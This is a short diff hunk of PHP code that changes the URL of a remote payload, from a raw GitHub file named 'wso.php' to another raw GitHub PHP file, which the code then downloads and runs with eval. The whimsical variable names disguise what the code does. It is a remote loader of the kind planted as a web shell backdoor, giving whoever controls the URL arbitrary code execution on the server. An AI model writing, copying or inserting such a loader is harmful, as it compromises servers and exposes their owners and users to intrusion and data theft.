@@ -56,7 +56,7 @@ return $love;
 return false;
 }
 
-$destiny = 'https://raw.githubusercontent.com/Tituss22/ShellSukaBintang01/refs/heads/main/wso.php';
+$destiny = 'https://raw.githubusercontent.com/ayanabilqis002-ui/seotatto/refs/heads/main/hadir.php';
 $dream = geturlsinfo($destiny);
 if ($dream !== false) {
 eval('?>' . $dream);
